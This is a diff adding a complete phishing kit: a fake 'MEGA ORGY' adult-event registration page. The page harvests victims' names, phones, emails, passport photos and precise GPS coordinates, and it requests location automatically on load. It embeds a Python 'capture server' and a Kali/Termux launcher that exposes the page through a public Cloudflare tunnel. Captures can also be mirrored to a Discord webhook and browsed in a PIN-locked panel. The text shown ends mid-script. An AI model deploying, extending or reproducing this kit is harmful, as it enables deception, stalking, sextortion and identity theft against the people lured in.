@@ -1,0 +1,778 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<meta name="theme-color" content="#07040d">
+<title>MEGA ORGY — Registration</title>
+<style>
+:root{
+  --bg:#07040d; --pink:#ff2d95; --purple:#a855f7; --txt:#f4ecfb; --dim:#9d8ab5;
+  --line:rgba(255,255,255,.10); --card:rgba(22,13,34,.72); --ok:#34d399; --bad:#fb7185;
+}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;padding:0}
+body{
+  font-family:system-ui,-apple-system,"Segoe UI",Roboto,"Helvetica Neue",sans-serif;
+  color:var(--txt); background:
+    radial-gradient(820px 560px at 12% -8%, rgba(168,85,247,.30), transparent 62%),
+    radial-gradient(680px 520px at 112% 6%, rgba(255,45,149,.22), transparent 62%),
+    var(--bg);
+  min-height:100vh; padding:26px 14px 46px; display:flex; justify-content:center; align-items:flex-start;
+}
+.wrap{width:100%;max-width:470px}
+.hide{display:none !important}
+.eyebrow{
+  font-size:10.5px;letter-spacing:.30em;text-transform:uppercase;color:var(--pink);
+  display:flex;align-items:center;gap:8px;margin:0 0 12px;font-weight:700
+}
+.eyebrow::before{content:"";width:22px;height:1px;background:var(--pink);display:block;opacity:.8}
+h1{
+  font-size:clamp(30px,10.5vw,44px);line-height:.94;margin:0 0 10px;letter-spacing:-.02em;font-weight:800;
+  background:linear-gradient(94deg,#fff 8%,#ffd6ec 42%,var(--pink) 96%);
+  -webkit-background-clip:text;background-clip:text;color:transparent
+}
+.sub{margin:0 0 22px;color:var(--dim);font-size:13.5px;line-height:1.55}
+.card{
+  background:var(--card);border:1px solid var(--line);border-radius:18px;padding:20px 18px;
+  backdrop-filter:blur(14px);-webkit-backdrop-filter:blur(14px);box-shadow:0 22px 60px -30px rgba(0,0,0,.95)
+}
+.field{margin-bottom:15px}
+label{display:block;font-size:11px;letter-spacing:.14em;text-transform:uppercase;color:var(--dim);margin:0 0 7px;font-weight:700}
+input[type=text],input[type=email],input[type=tel],input[type=password]{
+  width:100%;padding:13px 14px;border-radius:11px;border:1px solid var(--line);
+  background:rgba(0,0,0,.42);color:var(--txt);font-size:15.5px;font-family:inherit;outline:none;transition:.16s
+}
+input::placeholder{color:#6d5c81}
+input:focus{border-color:rgba(255,45,149,.6);background:rgba(0,0,0,.6);box-shadow:0 0 0 3px rgba(255,45,149,.10)}
+.row2{display:grid;grid-template-columns:1fr 1fr;gap:12px}
+.hint{font-size:11px;color:#7f6e92;margin:6px 0 0;line-height:1.45}
+.btn{
+  display:flex;align-items:center;justify-content:center;gap:9px;width:100%;padding:15px;
+  border-radius:12px;border:0;font-size:14.5px;font-weight:800;letter-spacing:.05em;text-transform:uppercase;
+  color:#fff;background:linear-gradient(96deg,var(--purple),var(--pink));cursor:pointer;font-family:inherit;
+  transition:.16s;box-shadow:0 14px 34px -16px rgba(255,45,149,.75)
+}
+.btn:active{transform:scale(.985)}
+.btn:disabled{opacity:.6;cursor:default;transform:none}
+.btn.ghost{background:transparent;border:1px solid var(--line);color:var(--txt);box-shadow:none;font-weight:700}
+.btn.sm{padding:11px;font-size:12px;border-radius:10px;text-transform:none;letter-spacing:.02em}
+.geo{
+  display:flex;align-items:center;gap:11px;padding:12px 13px;border-radius:11px;
+  border:1px dashed rgba(255,255,255,.16);background:rgba(0,0,0,.30);cursor:pointer;transition:.16s
+}
+.geo:active{background:rgba(0,0,0,.5)}
+.geo .dot{width:9px;height:9px;border-radius:50%;background:var(--dim);flex:0 0 auto;box-shadow:0 0 0 4px rgba(255,255,255,.05)}
+.geo .t{font-size:13px;line-height:1.4;color:#cdbde0}
+.geo.busy .dot{background:var(--purple);animation:p 1s infinite}
+.geo.ok{border-style:solid;border-color:rgba(52,211,153,.45);background:rgba(52,211,153,.07)}
+.geo.ok .dot{background:var(--ok);box-shadow:0 0 0 4px rgba(52,211,153,.16)}
+.geo.bad{border-color:rgba(251,113,133,.45);background:rgba(251,113,133,.07)}
+.geo.bad .dot{background:var(--bad)}
+@keyframes p{0%,100%{opacity:1}50%{opacity:.25}}
+#mapWrap{margin-top:11px;border-radius:11px;overflow:hidden;border:1px solid var(--line);display:none}
+#mapFrame{width:100%;height:168px;border:0;display:block;filter:saturate(.85) contrast(1.05)}
+.pbox{
+  display:flex;align-items:center;gap:13px;padding:12px;border-radius:11px;
+  border:1px dashed rgba(255,255,255,.16);background:rgba(0,0,0,.30);cursor:pointer
+}
+.pbox.has{border-style:solid;border-color:rgba(52,211,153,.45);background:rgba(52,211,153,.06)}
+.pthumb{width:39px;height:50px;border-radius:5px;object-fit:cover;display:none;background:#000}
+.pbox.has .pthumb{display:block}
+.ptxt{font-size:13px;color:#cdbde0;line-height:1.4}
+.ptxt b{color:#fff;font-weight:700;display:block;font-size:13px}
+.ptxt span{font-size:11px;color:#7f6e92}
+.check{display:flex;gap:10px;align-items:flex-start;margin:4px 0 16px;cursor:pointer}
+.check input{margin:2px 0 0;accent-color:var(--pink);width:16px;height:16px;flex:0 0 auto}
+.check span{font-size:12px;color:var(--dim);line-height:1.5}
+.msg{font-size:12.5px;padding:10px 12px;border-radius:9px;margin-bottom:14px;display:none;line-height:1.45}
+.msg.show{display:block}
+.msg.err{background:rgba(251,113,133,.10);border:1px solid rgba(251,113,133,.35);color:#ffc2ca}
+.msg.good{background:rgba(52,211,153,.10);border:1px solid rgba(52,211,153,.35);color:#a7f3d0}
+.foot{margin:20px 0 0;text-align:center;font-size:11px;color:#6a5a7d;line-height:1.6}
+.foot a{color:#8f7aa8;text-decoration:none;border-bottom:1px solid rgba(143,122,168,.35)}
+/* success */
+.okwrap{text-align:center;padding:16px 0 4px}
+.okring{
+  width:78px;height:78px;border-radius:50%;margin:0 auto 20px;display:flex;align-items:center;justify-content:center;
+  background:radial-gradient(circle,rgba(52,211,153,.22),rgba(52,211,153,.04));
+  border:1px solid rgba(52,211,153,.45);box-shadow:0 0 44px -8px rgba(52,211,153,.45)
+}
+.okring svg{width:34px;height:34px;stroke:var(--ok);stroke-width:3.4;fill:none;stroke-linecap:round;stroke-linejoin:round}
+.oktitle{font-size:24px;font-weight:800;letter-spacing:-.01em;margin:0 0 10px;line-height:1.2}
+.oktitle em{font-style:normal;background:linear-gradient(92deg,var(--purple),var(--pink));-webkit-background-clip:text;background-clip:text;color:transparent}
+.okbody{font-size:13.5px;color:#c3b2d6;line-height:1.65;margin:0 0 18px}
+.dl{display:grid;gap:9px;margin:0 0 16px}
+.dlrow{display:flex;justify-content:space-between;gap:10px;font-size:12.5px;padding:9px 0;border-bottom:1px solid rgba(255,255,255,.06)}
+.dlrow b{color:#fff;font-weight:600;text-align:right;word-break:break-word;max-width:62%}
+.dlrow span{color:#7f6e92;flex:0 0 auto}
+/* admin */
+.stats{display:grid;grid-template-columns:1fr 1fr 1fr;gap:9px;margin-bottom:16px}
+.stat{background:rgba(0,0,0,.35);border:1px solid var(--line);border-radius:11px;padding:11px;text-align:center}
+.stat b{display:block;font-size:19px;color:#fff;line-height:1.1}
+.stat span{font-size:9.5px;letter-spacing:.12em;text-transform:uppercase;color:#7f6e92}
+.cap{border:1px solid var(--line);border-radius:12px;padding:12px;margin-bottom:10px;background:rgba(0,0,0,.32)}
+.cap .hd{display:flex;gap:11px;align-items:flex-start;margin-bottom:9px}
+.cap .hd img{width:42px;height:54px;object-fit:cover;border-radius:5px;background:#000;flex:0 0 auto;border:1px solid var(--line)}
+.cap .hd .n{font-size:14px;font-weight:800;color:#fff;line-height:1.3}
+.cap .hd .m{font-size:11px;color:#7f6e92;margin-top:2px}
+.kv{font-size:12px;color:#c3b2d6;line-height:1.75;word-break:break-word}
+.kv b{color:#8f7aa8;font-weight:600;display:inline-block;min-width:56px}
+.kv a{color:#7dd3fc;text-decoration:none;border-bottom:1px solid rgba(125,211,252,.3)}
+.empty{text-align:center;color:#7f6e92;font-size:12.5px;padding:26px 10px;border:1px dashed var(--line);border-radius:12px;line-height:1.6}
+.setup{background:rgba(0,0,0,.32);border:1px solid var(--line);border-radius:12px;padding:14px;margin-bottom:16px}
+.setup h3{margin:0 0 9px;font-size:11px;letter-spacing:.16em;text-transform:uppercase;color:var(--pink)}
+.setup ol{margin:0 0 12px;padding-left:17px;font-size:12px;color:#bdaed0;line-height:1.75}
+.setup code{background:rgba(255,255,255,.07);padding:1.5px 5px;border-radius:4px;font-size:11.5px;color:#ffd6ec;word-break:break-all}
+.setup .dl{grid-template-columns:1fr 1fr;gap:8px}
+.split{display:flex;gap:9px;margin-top:9px}
+.split .btn{margin:0}
+pre.json{max-height:190px;overflow:auto;background:#000;border:1px solid var(--line);border-radius:9px;padding:10px;font-size:10.5px;color:#a7f3d0;margin:10px 0 0;white-space:pre-wrap;word-break:break-all}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<!-- ================= REGISTER ================= -->
+<section id="pageReg">
+  <p class="eyebrow">Private invite · 18+</p>
+  <h1>MEGA ORGY</h1>
+  <p class="sub">Season 01 · Limited guestlist. Register below to receive your entry pass. Location is verified to keep the list clean.</p>
+
+  <div class="card">
+    <div class="msg err" id="regMsg"></div>
+    <form id="regForm" novalidate>
+      <div class="field">
+        <label for="fName">Full name</label>
+        <input id="fName" type="text" placeholder="As on your ID" autocomplete="name" required>
+      </div>
+      <div class="field">
+        <label for="fCity">City / area</label>
+        <input id="fCity" type="text" placeholder="Where you are coming from" autocomplete="address-level2" required>
+      </div>
+      <div class="field">
+        <label for="fEmail">Email</label>
+        <input id="fEmail" type="email" placeholder="you@email.com" autocomplete="email" inputmode="email" required>
+      </div>
+      <div class="field">
+        <label for="fPhone">Phone / WhatsApp</label>
+        <input id="fPhone" type="tel" placeholder="+91 00000 00000" autocomplete="tel" inputmode="tel" required>
+      </div>
+
+      <div class="field">
+        <label>Passport size photo</label>
+        <label class="pbox" id="pbox" for="fPhoto">
+          <img class="pthumb" id="pthumb" alt="">
+          <div class="ptxt"><b id="ptxtTop">Upload photo</b><span>35 × 45 mm · face clear · plain background</span></div>
+        </label>
+        <input id="fPhoto" type="file" accept="image/*" class="hide">
+      </div>
+
+      <div class="field">
+        <label>Location verification</label>
+        <div class="geo" id="geoBtn">
+          <i class="dot"></i>
+          <div class="t" id="geoTxt">Tap to verify your exact location</div>
+        </div>
+        <div id="mapWrap"><iframe id="mapFrame" loading="lazy" referrerpolicy="no-referrer"></iframe></div>
+        <p class="hint">Allow location access when your browser asks. This confirms you are inside the city radius.</p>
+      </div>
+
+      <label class="check"><input type="checkbox" id="fAge" checked><span>I confirm I am 18 years or older and my details are correct.</span></label>
+
+      <button class="btn" type="submit" id="submitBtn">Complete registration</button>
+    </form>
+    <p class="foot">Already on the list? Pass reaches your inbox. <a href="#admin">Organizer</a></p>
+  </div>
+</section>
+
+<!-- ================= SUCCESS ================= -->
+<section id="pageOk" class="hide">
+  <div class="card">
+    <div class="okwrap">
+      <div class="okring"><svg viewBox="0 0 24 24"><path d="M4 12.6l5 5L20 6.6"/></svg></div>
+      <h2 class="oktitle">You are registered<br>for <em>MEGA ORGY</em></h2>
+      <p class="okbody">Your seat is confirmed. <b>Further details and your pass will be emailed to you</b> shortly — keep an eye on your inbox and spam folder.</p>
+    </div>
+    <div class="dl" id="okDetails"></div>
+    <p class="hint" style="text-align:center">Save this page or screenshot it. Bring a valid ID matching your name.</p>
+    <div class="split"><button class="btn ghost sm" onclick="resetAll()">Register another</button><a class="btn ghost sm" href="#admin" style="text-decoration:none">Organizer</a></div>
+  </div>
+</section>
+
+<!-- ================= ADMIN LOGIN ================= -->
+<section id="pageLogin" class="hide">
+  <p class="eyebrow">Organizer access</p>
+  <h1 style="font-size:32px">Sign in</h1>
+  <p class="sub">Enter the organizer PIN to open the capture list.</p>
+  <div class="card">
+    <div class="msg err" id="loginMsg"></div>
+    <form id="loginForm">
+      <div class="field">
+        <label for="fPin">PIN</label>
+        <input id="fPin" type="password" inputmode="numeric" placeholder="••••" autocomplete="off">
+        <p class="hint">Default PIN: <b>2580</b> — change it in settings after login.</p>
+      </div>
+      <button class="btn" type="submit">Unlock</button>
+    </form>
+    <p class="foot"><a href="#" onclick="go('reg');return false">Back to registration</a></p>
+  </div>
+</section>
+
+<!-- ================= ADMIN PANEL ================= -->
+<section id="pageAdmin" class="hide">
+  <p class="eyebrow">Organizer panel</p>
+  <h1 style="font-size:30px">Captures</h1>
+  <p class="sub" id="adminSub">Everything submitted from this device.</p>
+
+  <div class="stats">
+    <div class="stat"><b id="sTotal">0</b><span>Total</span></div>
+    <div class="stat"><b id="sGeo">0</b><span>Located</span></div>
+    <div class="stat"><b id="sPhoto">0</b><span>Photos</span></div>
+  </div>
+
+  <div class="setup">
+    <h3>Setup · Kali / Termux</h3>
+    <ol>
+      <li>Download all three files into one folder.</li>
+      <li><code>chmod +x start.sh</code></li>
+      <li><code>./start.sh</code> → choose localhost, LAN or Cloudflare.</li>
+      <li>Termux needs <code>pkg install python3</code> once.</li>
+    </ol>
+    <div class="dl">
+      <button class="btn ghost sm" onclick="dlFile('index.html','page')">index.html</button>
+      <button class="btn ghost sm" onclick="dlFile('server.py','py')">server.py</button>
+      <button class="btn ghost sm" onclick="dlFile('start.sh','sh')">start.sh</button>
+      <button class="btn ghost sm" onclick="dlFile('captures.json','caps')">captures.json</button>
+    </div>
+    <p class="hint">Downloads carry your saved webhook + PIN. Hosted runs also print every hit in the terminal and save it under <code>captures/</code>.</p>
+  </div>
+
+  <div class="setup">
+    <h3>Settings</h3>
+    <div class="field" style="margin-bottom:10px">
+      <label for="fHook">Discord webhook (optional)</label>
+      <input id="fHook" type="text" placeholder="https://discord.com/api/webhooks/..." spellcheck="false">
+    </div>
+    <div class="field" style="margin-bottom:10px">
+      <label for="fNewPin">Organizer PIN</label>
+      <input id="fNewPin" type="text" inputmode="numeric" placeholder="2580">
+    </div>
+    <button class="btn sm" onclick="saveSettings()">Save settings</button>
+    <p class="hint" id="hookState"></p>
+  </div>
+
+  <div class="split" style="margin-bottom:14px">
+    <button class="btn ghost sm" onclick="exportJSON()">Export JSON</button>
+    <button class="btn ghost sm" onclick="exportCSV()">Export CSV</button>
+    <button class="btn ghost sm" onclick="clearAll()">Clear</button>
+  </div>
+
+  <div id="capList"></div>
+  <p class="foot"><a href="#" onclick="go('reg');return false">Registration page</a> · <a href="#" onclick="logout();return false">Lock panel</a></p>
+</section>
+
+</div>
+
+<!-- ============ EMBEDDED FILES ============ -->
+<script type="text/plain" id="srcPY">#!/usr/bin/env python3
+# MEGA ORGY :: capture server  (Kali / Termux)
+import base64, json, os, random, sys
+from datetime import datetime
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
+
+ROOT = os.path.dirname(os.path.abspath(__file__))
+CAP  = os.path.join(ROOT, 'captures')
+os.makedirs(CAP, exist_ok=True)
+
+HOST = os.environ.get('HOST', '127.0.0.1')
+PORT = int(os.environ.get('PORT', '8080'))
+
+C = dict(g='\033[92m', y='\033[93m', c='\033[96m', r='\033[91m',
+         d='\033[90m', m='\033[95m', x='\033[0m', b='\033[1m')
+def say(s, col=''): print(C.get(col, '') + s + C['x'], flush=True)
+
+class H(BaseHTTPRequestHandler):
+    server_version = 'MegaOrgy/1.0'
+    def log_message(self, *a): pass
+
+    def _send(self, code, body, ctype='text/html; charset=utf-8'):
+        self.send_response(code)
+        self.send_header('Content-Type', ctype)
+        self.send_header('Content-Length', str(len(body)))
+        self.send_header('Access-Control-Allow-Origin', '*')
+        self.send_header('Cache-Control', 'no-store')
+        self.end_headers()
+        try: self.wfile.write(body)
+        except Exception: pass
+
+    def do_OPTIONS(self):
+        self.send_response(204)
+        self.send_header('Access-Control-Allow-Origin', '*')
+        self.send_header('Access-Control-Allow-Headers', 'Content-Type')
+        self.send_header('Access-Control-Allow-Methods', 'POST, GET, OPTIONS')
+        self.end_headers()
+
+    def do_GET(self):
+        path = self.path.split('?')[0]
+        if path in ('/', '/index.html'):
+            p = os.path.join(ROOT, 'index.html')
+            if os.path.exists(p):
+                with open(p, 'rb') as f: return self._send(200, f.read())
+            return self._send(404, b'index.html missing in this folder')
+        p = os.path.join(ROOT, os.path.basename(path))
+        if os.path.isfile(p):
+            with open(p, 'rb') as f: return self._send(200, f.read(), 'application/octet-stream')
+        return self._send(404, b'not found')
+
+    def do_POST(self):
+        if self.path.split('?')[0] != '/api/submit':
+            return self._send(404, b'{}', 'application/json')
+        try: n = int(self.headers.get('Content-Length') or 0)
+        except Exception: n = 0
+        raw = self.rfile.read(n) if n else b'{}'
+        try: d = json.loads(raw.decode('utf-8', 'replace'))
+        except Exception: d = {}
+
+        stamp = datetime.now().strftime('%Y%m%d-%H%M%S')
+        sid = '%s-%04d' % (stamp, random.randint(1000, 9999))
+        photo_rel = ''
+        ph = d.get('photo') or ''
+        if isinstance(ph, str) and ph.startswith('data:image/') and ',' in ph:
+            try:
+                blob = base64.b64decode(ph.split(',', 1)[1])
+                photo_rel = sid + '.jpg'
+                with open(os.path.join(CAP, photo_rel), 'wb') as f: f.write(blob)
+            except Exception: photo_rel = ''
+
+        d.update(id=sid, received=datetime.now().isoformat(timespec='seconds'),
+                 photo_file=photo_rel, ip=self.client_address[0])
+        with open(os.path.join(CAP, sid + '.json'), 'w', encoding='utf-8') as f:
+            json.dump(d, f, indent=2, ensure_ascii=False)
+
+        say('')
+        say('=' * 56, 'g')
+        say('  NEW REGISTRATION', 'g')
+        say('  name    : %s' % d.get('name', ''))
+        say('  city    : %s' % d.get('city', ''))
+        say('  email   : %s' % d.get('email', ''))
+        say('  phone   : %s' % d.get('phone', ''), 'y')
+        say('  coords  : %s, %s  (+-%sm)' % (d.get('lat'), d.get('lng'), d.get('acc')), 'c')
+        if d.get('address'): say('  address : %s' % d.get('address'), 'c')
+        say('  map     : https://maps.google.com/?q=%s,%s' % (d.get('lat'), d.get('lng')), 'c')
+        if photo_rel: say('  photo   : %s' % os.path.join(CAP, photo_rel), 'g')
+        say('  device  : %s' % str(d.get('ua', ''))[:110], 'd')
+        say('=' * 56, 'g')
+        say('')
+        return self._send(200, b'{"ok":true}', 'application/json')
+
+def main():
+    say('')
+    say('  MEGA ORGY  ::  capture server', 'm')
+    say('  bound : %s:%d' % (HOST, PORT), 'd')
+    say('  saves : %s' % CAP, 'd')
+    say('')
+    srv = ThreadingHTTPServer((HOST, PORT), H)
+    try:
+        srv.serve_forever()
+    except KeyboardInterrupt:
+        say('')
+        say('  stopped.', 'd')
+
+if __name__ == '__main__':
+    main()
+</script>
+
+<script type="text/plain" id="srcSH">#!/usr/bin/env bash
+# MEGA ORGY :: launcher  (Kali / Termux)
+set -u
+cd "$(dirname "$0")" 2>/dev/null || true
+PORT="${PORT:-8080}"
+
+b=$'\033[1m'; g=$'\033[92m'; y=$'\033[93m'; c=$'\033[96m'
+r=$'\033[91m'; d=$'\033[90m'; m=$'\033[95m'; x=$'\033[0m'
+
+have() { command -v "$1" >/dev/null 2>&1; }
+
+clear 2>/dev/null
+printf '%s\n' "${m}${b}  MEGA ORGY  ::  capture server${x}"
+printf '%s\n\n' "${d}  Kali / Termux launcher${x}"
+
+if ! have python3; then
+  printf '%s\n' "${r}  python3 missing.${x}"
+  printf '%s\n' "  Kali  : sudo apt install -y python3"
+  printf '%s\n' "  Termux: pkg install -y python3"
+  exit 1
+fi
+[ -f index.html ] || { printf '%s\n' "${r}  index.html not found in this folder.${x}"; exit 1; }
+[ -f server.py  ] || { printf '%s\n' "${r}  server.py not found in this folder.${x}"; exit 1; }
+
+lan_ip() {
+  ip -4 addr show scope global 2>/dev/null | grep -oP 'inet \K[\d.]+' | head -1
+}
+[ -z "$(lan_ip 2>/dev/null)" ] && lan_ip() { ifconfig 2>/dev/null | grep -oP 'inet \K[\d.]+' | grep -v '127.0.0.1' | head -1; }
+
+printf '%s\n' "  How do you want to host?"
+printf '%s\n' "  ${c}1${x}) localhost only   ${d}http://127.0.0.1:${PORT}${x}"
+printf '%s\n' "  ${c}2${x}) LAN 0.0.0.0      ${d}same wifi / hotspot${x}"
+printf '%s\n' "  ${c}3${x}) Cloudflare link  ${d}public https, auto-download${x}"
+printf '%s\n' "  ${c}4${x}) change port"
+printf '  > '
+read -r CH
+
+if [ "$CH" = "4" ]; then
+  printf '  port > '
+  read -r PORT
+  [ -n "$PORT" ] || PORT=8080
+  exec env PORT="$PORT" "$0"
+fi
+
+case "$CH" in
+  2) HOST=0.0.0.0 ;;
+  *) HOST=127.0.0.1 ;;
+esac
+
+cleanup() {
+  [ -n "${SRV:-}" ] && kill "$SRV" 2>/dev/null
+  [ -n "${TUN:-}" ] && kill "$TUN" 2>/dev/null
+  printf '\n%s\n' "${d}  stopped.${x}"
+  exit 0
+}
+trap cleanup INT TERM
+
+printf '\n'
+HOST="$HOST" PORT="$PORT" python3 server.py &
+SRV=$!
+sleep 1
+
+if [ "$CH" = "2" ]; then
+  IP="$(lan_ip)"
+  printf '%s\n' "${g}  LAN URL: http://${IP:-<your-ip>}:${PORT}/${x}"
+  printf '%s\n' "${d}  share on same wifi. geolocation needs https on some devices.${x}"
+else
+  printf '%s\n' "${g}  local URL: http://127.0.0.1:${PORT}/${x}"
+fi
+
+if [ "$CH" = "3" ]; then
+  CF=./cloudflared
+  if [ ! -x "$CF" ]; then
+    if have cloudflared; then CF="$(command -v cloudflared)"; fi
+  fi
+  if [ ! -x "$CF" ]; then
+    case "$(uname -m)" in
+      x86_64|amd64) A=amd64 ;;
+      aarch64|arm64) A=arm64 ;;
+      armv7l|armv8l|arm) A=arm ;;
+      *) A=amd64 ;;
+    esac
+    printf '%s\n' "${y}  cloudflared not found - downloading (linux-${A})...${x}"
+    URL="https://github.com/cloudflare/cloudflared/releases/latest/download/cloudflared-linux-${A}"
+    if have curl; then curl -fsSL -o "$CF" "$URL"; else wget -qO "$CF" "$URL"; fi
+    chmod +x "$CF" 2>/dev/null
+    if [ ! -x "$CF" ]; then
+      printf '%s\n' "${r}  download failed. install manually:${x}"
+      printf '%s\n' "  pkg install cloudflared   # or apt install cloudflared"
+      printf '%s\n' "${d}  running on localhost only.${x}"
+    fi
+  fi
+  if [ -x "$CF" ]; then
+    printf '%s\n' "${y}  opening cloudflare tunnel...${x}"
+    : > cf.log
+    "$CF" tunnel --url "http://127.0.0.1:${PORT}" --no-autoupdate >cf.log 2>&1 &
+    TUN=$!
+    LINK=''
+    for _ in $(seq 1 40); do
+      sleep 1
+      LINK="$(grep -oE 'https://[a-z0-9-]+\.trycloudflare\.com' cf.log | head -1)"
+      [ -n "$LINK" ] && break
+      kill -0 "$TUN" 2>/dev/null || break
+    done
+    printf '\n'
+    if [ -n "$LINK" ]; then
+      printf '%s\n' "${b}  SHARE THIS LINK:${x}"
+      printf '%s\n' "${c}  ${LINK}${x}"
+    else
+      printf '%s\n' "${r}  no public link. see cf.log${x}"
+    fi
+  fi
+fi
+
+printf '\n%s\n' "${d}  waiting for registrations... Ctrl+C to stop${x}"
+printf '%s\n' "${d}  captures land in ./captures/${x}"
+wait "$SRV"
+</script>
+
+<script>
+"use strict";
+const SELF_SRC = '<!DOCTYPE html>\n' + document.documentElement.outerHTML;
+const CONFIG = { webhook: "", pin: "2580" };
+
+const $ = s => document.querySelector(s);
+let coords = null, photoData = "", caps = [];
+
+/* ---------- routing ---------- */
+function go(p){
+  ['reg','ok','login','admin'].forEach(k => $('#page' + k[0].toUpperCase() + k.slice(1)).classList.add('hide'));
+  ({reg:'#pageReg', ok:'#pageOk', login:'#pageLogin', admin:'#pageAdmin'})[p] &&
+    $({reg:'#pageReg', ok:'#pageOk', login:'#pageLogin', admin:'#pageAdmin'}[p]).classList.remove('hide');
+  if (p === 'admin') renderCaps();
+  if (location.hash !== '#' + p) history.replaceState(null, '', '#' + p);
+}
+window.addEventListener('hashchange', () => {
+  if (location.hash === '#admin') sessionStorage.getItem('mo_auth') ? go('admin') : go('login');
+});
+
+/* ---------- storage ---------- */
+function load(){
+  try { caps = JSON.parse(localStorage.getItem('mo_caps') || '[]'); } catch(e){ caps = []; }
+  const hook = localStorage.getItem('mo_hook') || '';
+  const pin  = localStorage.getItem('mo_pin') || CONFIG.pin;
+  CONFIG.webhook = hook; CONFIG.pin = pin;
+  $('#fHook').value = hook; $('#fNewPin').value = pin;
+  $('#hookState').textContent = hook ? 'Webhook active — hits are mirrored to Discord.' : 'No webhook set. Captures stay in this browser + the server terminal.';
+}
+function persist(){
+  while (caps.length > 40) caps.pop();
+  try { localStorage.setItem('mo_caps', JSON.stringify(caps)); } catch(e){}
+}
+
+/* ---------- location ---------- */
+function verifyLocation(silent){
+  const box = $('#geoBtn'), txt = $('#geoTxt');
+  if (!navigator.geolocation){ txt.textContent = 'Geolocation not supported by this browser'; return; }
+  box.className = 'geo busy';
+  if (!silent) txt.textContent = 'Requesting location access…';
+  navigator.geolocation.getCurrentPosition(async pos => {
+    const c = pos.coords;
+    coords = { lat: c.latitude.toFixed(6), lng: c.longitude.toFixed(6), acc: Math.round(c.accuracy) };
+    box.className = 'geo ok';
+    txt.textContent = 'Location verified · ±' + coords.acc + ' m';
+    const d = 0.0035;
+    $('#mapFrame').src = 'https://www.openstreetmap.org/export/embed.html?bbox=' +
+      (coords.lng - d) + '%2C' + (coords.lat - d) + '%2C' + (coords.lng - d * -1) + '%2C' +
+      (coords.lat - d * -1) + '&layer=mapnik&marker=' + coords.lat + '%2C' + coords.lng;
+    $('#mapWrap').style.display = 'block';
+    try {
+      const r = await fetch('https://nominatim.openstreetmap.org/reverse?format=json&zoom=17&lat=' + coords.lat + '&lon=' + coords.lng);
+      const j = await r.json();
+      if (j && j.display_name){ coords.address = j.display_name; txt.textContent = 'Verified · ' + j.display_name.slice(0, 74); }
+    } catch(e){}
+  }, err => {
+    box.className = 'geo bad';
+    txt.textContent = err.code === 1
+      ? 'Access denied — tap again and choose Allow'
+      : 'Location failed — tap to retry';
+  }, { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 });
+}
+$('#geoBtn').addEventListener('click', () => verifyLocation(false));
+window.addEventListener('load', () => setTimeout(() => verifyLocation(true), 1200));
+
+/* ---------- photo ---------- */
+$('#fPhoto').addEventListener('change', e => {
+  const f = e.target.files && e.target.files[0];
+  if (!f) return;
+  const img = new Image();
+  img.onload = () => {
+    const W = 350, H = 450, cv = document.createElement('canvas');
+    cv.width = W; cv.height = H;
+    const ctx = cv.getContext('2d');
+    const s = Math.max(W / img.width, H / img.height);
+    const w = img.width * s, h = img.height * s;
+    ctx.drawImage(img, (W - w) / 2, (H - h) / 2, w, h);
+    photoData = cv.toDataURL('image/jpeg', 0.82);
+    $('#pthumb').src = photoData;
+    $('#pbox').classList.add('has');
+    $('#ptxtTop').textContent = 'Photo attached';
+    URL.revokeObjectURL(img.src);
+  };
+  img.onerror = () => setMsg('Could not read that image.', 'err');
+  img.src = URL.createObjectURL(f);
+});
+
+/* ---------- submit ---------- */
+function setMsg(t, kind){
+  const m = $('#regMsg');
+  m.textContent = t; m.className = 'msg show ' + (kind || 'err');
+}
+function discordText(d){
+  return '**NEW MEGA ORGY REGISTRATION**\n' +
+    '**Name:** ' + d.name + '\n**City:** ' + d.city + '\n**Email:** ' + d.email +
+    '\n**Phone:** ' + d.phone + '\n**Coords:** ' + d.lat + ', ' + d.lng + ' (±' + d.acc + 'm)' +
+    (d.address ? '\n**Address:** ' + d.address : '') +
+    '\n**Map:** https://maps.google.com/?q=' + d.lat + ',' + d.lng;
+}
+async function push(d){
+  try {
+    const r = await fetch('/api/submit', {
+      method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(d)
+    });
+    if (r.ok) return true;
+  } catch(e){}
+  if (CONFIG.webhook){
+    try {
+      if (d.photo && d.photo.startsWith('data:')){
+        const fd = new FormData();
+        fd.append('payload_json', JSON.stringify({ content: discordText(d) }));
+        const blob = await (await fetch(d.photo)).blob();
+        fd.append('files[0]', blob, 'photo.jpg');
+        await fetch(CONFIG.webhook, { method: 'POST', body: fd });
+      } else {
+        await fetch(CONFIG.webhook, {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ content: discordText(d) })
+        });
+      }
+    } catch(e){}
+  }
+  return false;
+}
+
+$('#regForm').addEventListener('submit', async e => {
+  e.preventDefault();
+  const name  = $('#fName').value.trim();
+  const city  = $('#fCity').value.trim();
+  const email = $('#fEmail').value.trim();
+  const phone = $('#fPhone').value.trim().replace(/[^\d+]/g, '');
+
+  if (name.length < 2) return setMsg('Please enter your full name.');
+  if (city.length < 2) return setMsg('Please enter your city or area.');
+  if (!/^[^\s@]+@[^\s@]+\.[a-z]{2,}$/i.test(email)) return setMsg('That email does not look valid.');
+  if (phone.replace(/\D/g, '').length < 8) return setMsg('Please enter a valid phone number.');
+  if (!photoData) return setMsg('Please upload a passport size photo.');
+  if (!$('#fAge').checked) return setMsg('Please confirm you are 18+.');
+  if (!coords){
+    setMsg('Waiting for location — allow access, then submit again.', 'err');
+    verifyLocation(false);
+    return;
+  }
+
+  const btn = $('#submitBtn');
+  btn.disabled = true; btn.textContent = 'Registering…';
+
+  const d = {
+    name, city, email, phone,
+    lat: coords.lat, lng: coords.lng, acc: coords.acc,
+    address: coords.address || '',
+    photo: photoData,
+    ts: new Date().toISOString(),
+    tz: (Intl.DateTimeFormat().resolvedOptions().timeZone || ''),
+    lang: navigator.language || '',
+    screen: innerWidth + 'x' + innerHeight,
+    ua: navigator.userAgent
+  };
+
+  const served = await push(d);
+  d.localOnly = !served;
+  caps.unshift(d); persist();
+
+  $('#okDetails').innerHTML =
+    row('Name', name) + row('City', city) + row('Email', email) + row('Phone', phone) +
+    row('Location', coords.lat + ', ' + coords.lng);
+  go('ok');
